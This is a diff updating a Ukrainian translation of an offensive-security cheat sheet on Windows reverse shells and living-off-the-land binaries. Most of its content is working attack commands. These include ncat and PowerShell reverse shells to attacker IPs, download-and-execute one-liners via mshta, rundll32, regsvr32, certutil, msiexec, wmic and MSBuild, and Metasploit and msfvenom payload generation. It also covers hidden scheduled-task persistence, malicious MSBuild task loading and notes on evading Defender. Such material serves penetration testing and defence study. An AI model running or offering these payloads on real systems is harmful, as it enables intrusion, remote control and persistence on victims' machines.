@@ -1,13 +1,13 @@
-# <span class="translation-source-anchor" id="shells---windows"></span>Шели - Windows
+# <span class="translation-source-anchor" id="shells---windows"></span>Оболонки — Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Lolbas
+## <span class="translation-source-anchor" id="lolbas"></span>Living off the Land Binaries and Scripts
 
-Сайт [lolbas-project.github.io](https://lolbas-project.github.io/) призначений для Windows, так само як [https://gtfobins.github.io/](https://gtfobins.github.io/) — для Linux.<sup>[[13]](#references)[[14]](#references)</sup>
-Windows використовує токени доступу та привілеї для захисту процесів, а Windows 11 також містить необов’язкову команду `sudo`.<sup>[[11]](#references)[[12]](#references)</sup> Корисно знати, **як** деякі **бінарні файли** можна використовувати не за призначенням для виконання неочікуваних дій, як-от **виконання довільного коду**.<sup>[[13]](#references)</sup>
+Сторінка [lolbas-project.github.io](https://lolbas-project.github.io/) призначена для Windows, так само як [https://gtfobins.github.io/](https://gtfobins.github.io/) — для Linux.<sup>[[13]](#references)[[14]](#references)</sup>
+Windows використовує маркери доступу та привілеї для захисту процесів, а Windows 11 також має необов’язкову команду `sudo`.<sup>[[11]](#references)[[12]](#references)</sup> Варто знати **як** деякі **бінарні файли** можна використовувати не за призначенням, щоб виконувати неочікувані дії, як-от **виконання довільного коду**.<sup>[[13]](#references)</sup>
 
-Наведені нижче базові payload-и для зворотних шелів Windows також задокументовані в шпаргалках HighOn.Coffee і PayloadsAllTheThings; адаптуйте шляхи та встановлені інтерпретатори до цільової системи.<sup>[[1]](#references)[[4]](#references)</sup>
+Наведені нижче базові корисні навантаження Windows для зворотної оболонки також описані в шпаргалках HighOn.Coffee та PayloadsAllTheThings; для цільової системи налаштуйте шляхи й установлені інтерпретатори.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -25,7 +25,7 @@ ncat.exe <Attacker_IP> <PORT>  -e "cmd.exe /c (cmd.exe  2>&1)"
 ncat.exe <Attacker_IP> <PORT eg.443> --ssl -e "cmd.exe /c (cmd.exe  2>&1)"
 ```
 
-зловмисник
+атакувальник
 
 ```
 ncat -l <PORT>
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**[sbd](https://www.kali.org/tools/sbd/) — портативна та безпечна альтернатива Netcat**. Вона працює в Unix-подібних системах і Win32. Завдяки таким можливостям, як надійне шифрування, виконання програм, налаштування вихідних портів і безперервне повторне підключення, sbd є універсальним рішенням для зв’язку через TCP/IP. Користувачі Windows можуть використовувати версію sbd.exe із дистрибутива Kali Linux як надійну заміну Netcat.<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) — портативна й безпечна альтернатива Netcat**. Вона працює в Unix-подібних системах і Win32. Завдяки таким можливостям, як надійне шифрування, виконання програм, налаштовувані вихідні порти та постійне повторне з’єднання, sbd є універсальним рішенням для зв’язку через TCP/IP. Користувачі Windows можуть використовувати версію sbd.exe з дистрибутива Kali Linux як надійну заміну Netcat.<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -96,7 +96,7 @@ openssl s_client -quiet -connect <ATTACKER_IP>:<PORT1>|/bin/bash|openssl s_clien
 openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_client -quiet -connect <ATTACKER_IP>:<PORT2>
 ```
 
-## Powershell
+## PowerShell
 
 ```bash
 powershell -exec bypass -c "(New-Object Net.WebClient).Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;iwr('http://10.2.0.5/shell.ps1')|iex"
@@ -106,22 +106,22 @@ echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/Power
 ```
 
 Процес, що виконує мережевий виклик: **powershell.exe**\
-Корисне навантаження записано на диск: **НІ** (_принаймні я ніде не зміг його знайти за допомогою procmon !_).<sup>[[5]](#references)</sup>
+Корисне навантаження записано на диск: **НІ** (_принаймні, я ніде не зміг його знайти за допомогою procmon !_).<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
 Процес, що виконує мережевий виклик: **svchost.exe**\
-Пейлоад, записаний на диск: **локальний кеш клієнта WebDAV**.<sup>[[5]](#references)</sup>
+Корисне навантаження записано на диск: **локальний кеш клієнта WebDAV**.<sup>[[5]](#references)</sup>
 
-**Однорядкова команда:**
+**Коротко:**
 
 ```bash
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
-**Докладніше про різні PowerShell shell-и — наприкінці цього документа**
+**Докладніше про різні оболонки PowerShell — наприкінці цього документа**
 
 ## Mshta
 
@@ -139,15 +139,15 @@ mshta http://webserver/payload.hta
 mshta \\webdavserver\folder\payload.hta
 ```
 
-#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Приклад зворотної оболонки hta-psh (використання hta для завантаження й виконання бекдора PS)**
+#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Приклад зворотної оболонки hta-psh (використання hta для завантаження та виконання бекдора PS)**
 
 ```xml
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**Ви можете дуже легко завантажити й запустити зомбі Koadic за допомогою стейджера hta**.<sup>[[3]](#references)</sup>
+**За допомогою стейджера hta можна дуже легко завантажити й виконати зомбі Koadic**.<sup>[[3]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="hta-example"></span>Приклад hta
+#### <span class="translation-source-anchor" id="hta-example"></span>приклад hta
 
 [**Звідси**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
 
@@ -166,7 +166,7 @@ mshta \\webdavserver\folder\payload.hta
 </html>
 ```
 
-#### **mshta - sct**
+#### <span class="translation-source-anchor" id="mshta---sct"></span>**mshta — sct**
 
 [**Звідси**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
 
@@ -186,7 +186,7 @@ mshta \\webdavserver\folder\payload.hta
 </scriptlet>
 ```
 
-#### **Mshta - Metasploit**
+#### <span class="translation-source-anchor" id="mshta---metasploit"></span>**Mshta — Metasploit**
 
 ```bash
 use exploit/windows/misc/hta_server
@@ -199,11 +199,11 @@ msf exploit(windows/misc/hta_server) > exploit
 Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given in the output of metasploit
 ```
 
-**Виявляється захисним ПЗ**
+**Виявляється Defender**
 
 ## **Rundll32**
 
-[**Приклад DLL «Hello World»**](https://github.com/carterjones/hello-world-dll)
+[**Приклад «Hello World» для DLL**](https://github.com/carterjones/hello-world-dll)
 
 - [Звідси](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
@@ -215,13 +215,13 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**Виявляється захисними засобами**
+**Виявляється Defender**
 
-**Rundll32 - sct**
+**Rundll32 — sct**
 
-Повторно використайте скриптлет із розділу [mshta - sct](#mshta-sct); його початковий коментар містить відповідну команду запуску `rundll32.exe`.<sup>[[8]](#references)</sup>
+Повторно використайте скриптлет із розділу [mshta — sct](#mshta-sct); у його коментарі на початку наведено відповідний лаунчер `rundll32.exe`.<sup>[[8]](#references)</sup>
 
-#### **Rundll32 - Metasploit**
+#### <span class="translation-source-anchor" id="rundll32---metasploit"></span>**Rundll32 — Metasploit**
 
 ```bash
 use windows/smb/smb_delivery
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**Виявлено захисним засобом**
+**Виявляється Defender**
 
-#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – довільна експортована функція DLL з аргументом /i (обмеження запуску та закріплення)
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 — довільний експорт DLL із аргументом /i (контроль доступу та закріплення в системі)
 
-Окрім завантаження віддалених скриптлетів (`scrobj.dll`), `regsvr32.exe` може завантажити локальну DLL і викликати її експортовані функції `DllRegisterServer`/`DllUnregisterServer`. Спеціалізовані завантажувачі часто зловживають цим, щоб виконувати довільний код, маскуючись під підписаний LOLBin. Два прийоми, які спостерігалися на практиці:<sup>[[6]](#references)</sup>
+Окрім завантаження віддалених скриптлетів (`scrobj.dll`), `regsvr32.exe` завантажує локальну DLL і викликає її експорти `DllRegisterServer`/`DllUnregisterServer`. Спеціальні завантажувачі часто зловживають цим, щоб виконувати довільний код, маскуючись під підписаний LOLBin. У реальних атаках трапляються два прийоми:<sup>[[6]](#references)</sup>
 
-- Аргумент для обмеження запуску: DLL завершує роботу, якщо через `/i:<arg>` не передано певний параметр, наприклад `/i:--type=renderer` для імітації дочірніх процесів рендерингу Chromium. Це зменшує ймовірність випадкового виконання й ускладнює аналіз у пісочницях.
-- Закріплення: запланувати запуск DLL через `regsvr32` у тихому режимі та з високими привілеями, передавши потрібний аргумент `/i` і замаскувавши запуск під завдання оновлення:
+- Аргумент для контролю доступу: DLL завершує роботу, якщо через `/i:<arg>` не передано певний перемикач, наприклад `/i:--type=renderer`, щоб імітувати дочірні процеси рендерера Chromium. Це зменшує ймовірність випадкового виконання та ускладнює роботу пісочниць.
+- Закріплення: запланувати запуск `regsvr32` із DLL у тихому режимі та з підвищеними привілеями, передавши необхідний аргумент `/i`, і замаскувати це під завдання оновлення:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,7 +270,7 @@ regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
     -RunLevel Highest
   ```
 
-Див. також: варіант ClickFix із перенесенням вмісту буфера обміну до PowerShell, який завантажує JS-завантажувач, а згодом закріплюється за допомогою `regsvr32`.<sup>[[6]](#references)</sup>
+Див. також: варіант ClickFix із буфером обміну та PowerShell, який розміщує завантажувач JS, а згодом закріплюється за допомогою `regsvr32`.<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
@@ -295,7 +295,7 @@ regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 </scriptlet>
 ```
 
-#### **Regsvr32 - Metasploit**
+#### <span class="translation-source-anchor" id="regsvr32---metasploit"></span>**Regsvr32 — Metasploit**
 
 ```bash
 use multi/script/web_delivery
@@ -306,25 +306,25 @@ run
 #You will be given the command to run in the victim: regsvr32 /s /n /u /i:http://10.2.0.5:8080/82j8mC8JBblt.sct scrobj.dll
 ```
 
-**Ви можете дуже легко завантажити й запустити зомбі Koadic за допомогою стейджера regsvr**.<sup>[[3]](#references)</sup>
+**За допомогою стейджера regsvr дуже легко завантажити й виконати зомбі Koadic**.<sup>[[3]](#references)</sup>
 
 ## Certutil
 
 - [Звідси](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
-Завантажте B64dll, декодуйте його та запустіть.<sup>[[5]](#references)</sup>
+Завантажте B64dll, декодуйте його та виконайте.<sup>[[5]](#references)</sup>
 
 ```bash
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.dll & C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil /logfile= /LogToConsole=false /u payload.dll
 ```
 
-Завантажте B64exe, декодуйте його та запустіть.<sup>[[5]](#references)</sup>
+Завантажте B64exe, декодуйте його та виконайте.<sup>[[5]](#references)</sup>
 
 ```bash
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.exe & payload.exe
 ```
 
-**Виявляється захисним ПЗ**
+**Виявлено Захисником Windows**
 
 ## **Cscript/Wscript**
 
@@ -338,7 +338,7 @@ powershell.exe -c "(New-Object System.NET.WebClient).DownloadFile('http://10.2.0
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > shell.vbs
 ```
 
-**Виявляється захисним ПЗ**
+**Виявлено Захисником Windows**
 
 ## PS-Bat
 
@@ -347,7 +347,7 @@ msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > sh
 ```
 
 Процес, що виконує мережевий виклик: **svchost.exe**\
-Корисне навантаження, записане на диск: **локальний кеш клієнта WebDAV**.<sup>[[5]](#references)</sup>
+Корисне навантаження записано на диск: **локальний кеш клієнта WebDAV**.<sup>[[5]](#references)</sup>
 
 ```bash
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 > shell.bat
@@ -358,7 +358,7 @@ impacket-smbserver -smb2support kali `pwd`
 \\10.8.0.3\kali\shell.bat
 ```
 
-**Виявлено засобом захисту**
+**Виявлено Захисником Windows**
 
 ## **MSIExec**
 
@@ -369,7 +369,7 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.2.0.5 lport=1234 -f msi > s
 python -m SimpleHTTPServer 80
 ```
 
-Жертва:
+Victim:
 
 ```
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
@@ -401,7 +401,7 @@ wmic os get /format:"https://webserver/payload.xsl"
 
 **Не виявлено**
 
-**Ви можете дуже легко завантажити й запустити зомбі Koadic за допомогою стейджера wmic**.<sup>[[3]](#references)</sup>
+**Ви можете дуже легко завантажити й виконати Koadic zombie за допомогою стейджера wmic**.<sup>[[3]](#references)</sup>
 
 ## Msbuild
 
@@ -411,8 +411,8 @@ wmic os get /format:"https://webserver/payload.xsl"
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-Цей проєкт описує MSBuildShell як хост PowerShell, що може обходити обмеження білого списку застосунків і `powershell.exe` та надавати оболонку, подібну до PowerShell.<sup>[[16]](#references)</sup>\
-Просто завантажте й запустіть цей файл: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
+У цьому проєкті MSBuildShell описано як хост PowerShell, здатний обходити білий список застосунків і обмеження `powershell.exe`, а також надавати оболонку, схожу на PowerShell.<sup>[[16]](#references)</sup>\
+Просто завантажте це й виконайте: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
@@ -420,17 +420,43 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 **Не виявлено**
 
-Шкідливий проєкт C# також може запустити [ціль MSBuild часу проєктування під час відкриття у Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), ще до того, як хтось явно викличе `MSBuild.exe` або збере проєкт.<sup>[[28]](#references)</sup>
+Шкідливий проєкт C# також може запустити [ціль MSBuild на етапі проєктування під час відкриття у Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), перш ніж хтось явно викличе `MSBuild.exe` або збиратиме проєкт.<sup>[[28]](#references)</sup>
+
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Попередньо скомпільовані завдання .NET
+
+Замість вбудовування в проєкт коду C#, зареєструйте **DLL із попередньо скомпільованим завданням** за допомогою `UsingTask`.<sup>[[29]](#references)</sup> Посиланий клас має реалізовувати `Microsoft.Build.Framework.ITask`, зазвичай успадковуючи `Microsoft.Build.Utilities.Task` і перевизначаючи `Execute()`. Звичайної DLL .NET недостатньо.<sup>[[30]](#references)</sup>
+
+Netskope задокументувала наведений нижче файл проєкту (`NovosUpdater.csproj`) разом із перейменованим виконуваним файлом MSBuild для .NET Framework, підписаним Microsoft (`NovosUpdater.exe`), і DLL завдання в каталозі, доступному для запису користувачеві. Ціль викликає завдання, реалізоване в DLL, без вбудованого блоку `CodeTaskFactory`.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+У задокументованому випадку використовується перейменований виконуваний файл MSBuild:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Завантаження збірки:** відносний шлях у `AssemblyFile` обчислюється відносно каталогу файлу проєкту або targets-файлу, у якому оголошено `UsingTask`, **а не поточного каталогу оболонки**. Самої реєстрації недостатньо для завантаження збірки. MSBuild завантажує її під час першого використання завдання.<sup>[[29]](#references)</sup>
+
+**Середовище виконання та архітектура:** для `Runtime="CLR4"` потрібен MSBuild для .NET Framework. Версія MSBuild для .NET, яку використовує `dotnet build`, не може запускати завдання `CLR4`. Якщо запущений рушій не відповідає запитаному середовищу виконання або архітектурі, MSBuild може використати окремий процес хоста завдань замість виконання завдання в тому самому процесі.<sup>[[29]](#references)</sup>
 
 ## **CSC**
 
-Скомпілюйте код C# на машині жертви.<sup>[[17]](#references)[[18]](#references)</sup>
+Компілюйте код C# на комп’ютері жертви.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-Ви можете завантажити базову зворотну оболонку на C# звідси: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+Ви можете завантажити базову зворотну оболонку C# звідси: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
 **Не виявлено**
 
@@ -458,43 +484,43 @@ odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
-## <span class="translation-source-anchor" id="powershell-shells"></span>Оболонки Powershell
+## <span class="translation-source-anchor" id="powershell-shells"></span>Оболонки PowerShell
 
 ### PS-Nishang
 
 [https://github.com/samratashok/nishang](https://github.com/samratashok/nishang)
 
-У папці **Shells** є багато різних оболонок. Щоб завантажити та виконати Invoke-_PowerShellTcp.ps1_, створіть копію скрипта й додайте наприкінці файлу:<sup>[[19]](#references)</sup>
+У папці **Shells** є багато різних оболонок. Щоб завантажити й виконати Invoke-_PowerShellTcp.ps1_ , створіть копію скрипту та додайте в кінець файлу:<sup>[[19]](#references)</sup>
 
 ```
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-Запустіть вебсервер для роздачі скрипта та виконайте його на комп’ютері жертви:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+Запустіть вебсервер для роздачі скрипту та виконайте його на комп’ютері жертви:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 ```
 
-Defender не виявляє його як шкідливий код (поки що, станом на 03.04.2019).
+Defender поки що не виявляє його як шкідливий код (станом на 04.03.2019).
 
-**TODO: Перевірити інші оболонки nishang**
+**TODO: перевірити інші оболонки Nishang**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-Завантажте його, запустіть вебсервер і слухач, а потім виконайте його на боці жертви:<sup>[[22]](#references)</sup>
+Завантажте, запустіть вебсервер, запустіть слухач і виконайте його на комп’ютері жертви:<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-Defender не виявляє цей код як шкідливий (поки що, станом на 3/04/2019).
+Defender поки що не виявляє його як шкідливий код (станом на 04.03.2019).
 
 **Інші можливості powercat:**
 
-Bind shell, зворотний shell (TCP, UDP, DNS), перенаправлення портів, завантаження та вивантаження файлів, генерація пейлоадів, роздавання файлів...<sup>[[22]](#references)</sup>
+Оболонки з прив’язкою, зворотна оболонка (TCP, UDP, DNS), перенаправлення портів, завантаження й вивантаження файлів, створення корисного навантаження, роздача файлів...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,7 +543,7 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-Створіть лаунчер PowerShell, збережіть його у файлі, а потім завантажте й виконайте.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+Створіть програму запуску PowerShell, збережіть її у файл, а потім завантажте й виконайте.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
@@ -529,7 +555,7 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-Створіть версію бекдора metasploit для powershell за допомогою unicorn.<sup>[[24]](#references)</sup>
+Створіть версію бекдору Metasploit для PowerShell за допомогою unicorn.<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
@@ -541,7 +567,7 @@ python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 msfconsole -r unicorn.rc
 ```
 
-Запустіть вебсервер, який роздаватиме файл _powershell_attack.txt_, і виконайте на машині жертви:<sup>[[24]](#references)</sup>
+Запустіть вебсервер, що обслуговує файл _powershell_attack.txt_ , і виконайте на комп’ютері жертви:<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
@@ -549,24 +575,24 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 
 **Виявлено як шкідливий код**
 
-## <span class="translation-source-anchor" id="more"></span>Додатково
+## <span class="translation-source-anchor" id="more"></span>Докладніше
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) — консоль PS із попередньо завантаженими модулями PS для наступальних дій (зашифрованими)\
+Консоль PS [PS>Attack](https://github.com/jaredhaight/PSAttack) із попередньо завантаженими модулями PS для атак (зашифрованими)\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-WinPWN](https://github.com/SecureThisShit/WinPwn) — консоль PS із модулями PS для наступальних дій і виявленням проксі (IEX).<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) консоль PS із деякими модулями PS для атак і виявленням проксі (IEX).<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [Шпаргалка з reverse shell: PHP, ASP, Netcat, Bash і Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Gists Arno0x на GitHub](https://gist.github.com/Arno0x)
-- [3] [Koadic — фреймворк командування та керування через COM](https://www.hackingarticles.in/koadic-com-command-control-framework/)
-- [4] [Шпаргалка з reverse shell — PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [Однорядкові команди Windows для завантаження віддаленого payload і виконання довільного коду](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Check Point Research — Під прозорою завісою: від RAT до конструктора й розробника](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [7] [calc.hta — приклад зворотного виконання через HTA (gist Arno0x)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
-- [8] [scriptlet.sct — приклад скриптлета mshta/rundll32 (gist Arno0x)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
-- [9] [regsvr32.sct — приклад скриптлета Regsvr32 (gist Arno0x)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
-- [10] [wmic.xsl — приклад таблиці стилів WMIC XSL (gist Arno0x)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
+- [1] [Пам’ятка зі зворотних оболонок: PHP, ASP, Netcat, Bash і Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [GitHub Gists Arno0x](https://gist.github.com/Arno0x)
+- [3] [Koadic — фреймворк керування через COM](https://www.hackingarticles.in/koadic-com-command-control-framework/)
+- [4] [Шпаргалка зі зворотної оболонки — PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [Однорядкові команди Windows для завантаження віддаленого корисного навантаження та виконання довільного коду](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
+- [6] [Check Point Research — За завісою Pure: від RAT до конструктора й розробника](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [7] [calc.hta — приклад зворотного виконання HTA (gist Arno0x)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
+- [8] [scriptlet.sct — приклад scriptlet для mshta/rundll32 (gist Arno0x)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
+- [9] [regsvr32.sct — приклад scriptlet для Regsvr32 (gist Arno0x)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
+- [10] [wmic.xsl — приклад таблиці стилів XSL для WMIC (gist Arno0x)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
 - [11] [Токени доступу — програми Win32 (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Sudo для Windows (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
@@ -574,16 +600,19 @@ WinPWN](https://github.com/SecureThisShit/WinPwn) — консоль PS із м�
 - [15] [sbd | Інструменти Kali Linux](https://www.kali.org/tools/sbd/)
 - [16] [MSBuildShell](https://github.com/Cn33liz/MSBuildShell)
 - [17] [Параметри компілятора — правила мовних можливостей (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
-- [18] [Параметри компілятора — параметри виведення (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
+- [18] [Параметри компілятора — параметри виводу (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
 - [19] [Nishang](https://github.com/samratashok/nishang)
 - [20] [Invoke-WebRequest (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
 - [21] [Invoke-Expression (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.5)
 - [22] [powercat](https://github.com/besimorhino/powercat)
-- [23] [Empire (архівований репозиторій)](https://github.com/EmpireProject/Empire)
+- [23] [Empire (архівний репозиторій)](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
 - [26] [Вікі Empire](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Вікі Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
-- [28] [Unit 42 — кампанія Blinder Tunnel націлена на інфраструктуру Іраку](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [28] [Unit 42 — кампанія Blinder Tunnel атакує інфраструктуру Іраку](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
